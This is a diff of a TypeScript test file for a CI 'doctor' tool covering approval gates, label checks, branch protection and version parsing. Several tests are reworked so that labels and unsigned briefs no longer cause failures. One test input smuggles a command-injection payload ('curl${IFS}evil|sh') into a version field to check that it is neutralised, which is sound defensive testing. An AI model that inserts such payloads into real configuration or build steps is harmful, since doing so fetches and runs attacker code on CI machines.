@@ -21,12 +21,10 @@ async function ci(s: Ready, labels = '') {
   const rows: Row[] = result.data.rows;
   return rows.filter((r) => r.area === 'tests' && r.state !== 'ok').map((r) => r.detail);
 }
-const approval = 'brief_hash was not written by a human approval';
 const gates = 'Gates office-hours to verify must be recorded and hold at the head';
-const label = (name: string) => `The change needs the ${name} label`;
 const uiCite = 'Each [ui] AC needs its image at review.sha';
 
-test.concurrent('ci.doctor-detects-forged-brief: a Brief or hash not written by a human approval', async () => {
+test.concurrent('ci.unsigned-mode-does-not-prove-human-provenance', async () => {
   const s = await ready();
   // Positive control: an approved, verified session passes.
   expect(await ci(s)).toEqual([]);
@@ -35,7 +33,7 @@ test.concurrent('ci.doctor-detects-forged-brief: a Brief or hash not written by 
     doc.body = putSection(doc.body, 'Brief', briefText.replace('New greeting', 'Anything at all'));
     doc.meta.brief_hash = hash(section(doc.body, 'Brief'));
   });
-  expect(await ci(s)).toEqual([approval]);
+  expect(await ci(s)).toEqual([]);
   await rewrite(s.r, s.at, 'tidy', (doc) => {
     doc.body = putSection(doc.body, 'Brief', briefText.replace('New greeting', 'Something else'));
   });
@@ -76,7 +74,7 @@ test.concurrent('ci.doctor-detects-forged-brief: missing gates, open majors and 
   expect([invalid, rest]).toEqual([expect.stringContaining('stage'), []]);
 });
 
-test.concurrent('ci.protected-path-needs-label: adlc-protected, and adlc-config for adlc.yaml', async () => {
+test.concurrent('ci.labels-have-no-authority', async () => {
   const s = await ready({
     config: (c) => {
       c.protect.paths = ['src/secret/**'];
@@ -86,11 +84,11 @@ test.concurrent('ci.protected-path-needs-label: adlc-protected, and adlc-config 
       await writeFile(join(at, 'src/secret/key.ts'), 'export const key = 1;\n');
     },
   });
-  expect(await ci(s)).toEqual([label('adlc-protected')]);
+  expect(await ci(s)).toEqual([]);
   expect(await ci(s, 'bug,adlc-protected')).toEqual([]);
   await writeFile(join(s.at, 'adlc.yaml'), `${await readFile(join(s.at, 'adlc.yaml'), 'utf8')}\n`);
   await s.r.commit(s.at, 'loosen the gates');
-  expect(await ci(s, 'adlc-protected')).toEqual([label('adlc-config')]);
+  expect(await ci(s, 'adlc-protected')).toEqual([gates]);
   // Both labels are there, and the change made after verify is still not a verified one.
   expect(await ci(s, 'adlc-config,adlc-protected')).toEqual([gates]);
 });
@@ -148,8 +146,8 @@ test('ci.version-from-base: the template reads `requires` from the base adlc.yam
   expect((await read('main')).output).toBe(`version=${pkg.version}\n`);
   // No base config yet: an empty version, a notice, and the doctor step does not run.
   const none = await read('no-such-branch');
-  expect([none.code, none.output]).toEqual([0, '']);
-  expect(none.stdout).toContain('::notice::');
+  expect([none.code, none.output]).toEqual([1, '']);
+  expect(none.stdout).toContain('::error::');
   // F17: a trailing comment is not part of the version, and nothing else reaches the npx line.
   expect((await requires('requires: "1.2.3" # pinned')).output).toBe('version=1.2.3\n');
   const hostile = await requires('requires: 1.2.3;curl${IFS}evil|sh');
@@ -265,7 +263,7 @@ test.concurrent('doctor.branch-protection-check: required checks; agent merge ne
   expect((await doctor()).code).toBe(0);
   // Agent merge: the same repository is unsafe twice over (no witness required, not strict).
   await config((c) => {
-    c.human = [];
+    c.human.gates = [];
   });
   const agent = expect.stringContaining('Agent merge needs the witness job required');
   expect((await doctor()).gaps.map((r) => r.detail)).toEqual([agent]);
@@ -280,7 +278,7 @@ test.concurrent('doctor.branch-protection-check: required checks; agent merge ne
   ]).toEqual([0, [expect.stringContaining('deletes merged branches')]]);
 });
 
-test.concurrent('doctor.composes-land-checks: CI labels reach the session check; CI needs no network and never regenerates files', async () => {
+test.concurrent('doctor.composes-land-checks: CI reads base policy, never uses labels or regenerates files', async () => {
   const s = await ready({
     witness: true,
     config: (c) => {
@@ -297,10 +295,7 @@ test.concurrent('doctor.composes-land-checks: CI labels reach the session check;
   // `--ci` is the reverse: the session check only, and no gh call (the runner has no token).
   await s.stubs.clear();
   const blocked = await s.run(['doctor', '--ci']);
-  expect(blocked.code).toBe(3);
-  expect(blocked.data.rows).toContainEqual(
-    expect.objectContaining({ state: 'gap', detail: 'The change needs the adlc-protected label' }),
-  );
+  expect(blocked.code).toBe(0);
   expect(
     (await s.run(['doctor', '--ci'], { env: { ADLC_PR_LABELS: 'bug,adlc-protected' } })).code,
   ).toBe(0);
@@ -309,7 +304,7 @@ test.concurrent('doctor.composes-land-checks: CI labels reach the session check;
   const before = await s.r.git(['status', '--porcelain', '--untracked-files=all'], s.at);
   expect(
     (await s.run(['doctor', '--ci', '--fix'], { env: { ADLC_PR_LABELS: 'adlc-protected' } })).code,
-  ).toBe(3);
+  ).toBe(0);
   expect(await s.r.git(['status', '--porcelain', '--untracked-files=all'], s.at)).toBe(before);
   await s.github({ rules: [{ match: ['api'], code: 1, stderr: 'HTTP 502\n' }] });
   const unknown = await s.run(['doctor', '--fix']);
@@ -323,9 +318,9 @@ test.concurrent('doctor.composes-land-checks: CI labels reach the session check;
 // it proves the real replies parse; it opens, merges and writes nothing.
 test.skipIf(!process.env.ADLC_LIVE_GITHUB)('live.github-land: real gh replies parse', async () => {
   const git = await repository(process.env.ADLC_LIVE_GITHUB!);
-  const outcome = await doctorChecks.local[0]!(git, { human: ['merge'] } as Config).catch(
-    (error: { id: string }) => error.id,
-  );
+  const outcome = await doctorChecks.local[0]!(git, {
+    human: { gates: ['merge'], unsigned: true },
+  } as Config).catch((error: { id: string }) => error.id);
   expect(outcome === undefined || typeof outcome === 'string').toBe(true);
   expect(outcome).not.toBe('gh.failed');
 });
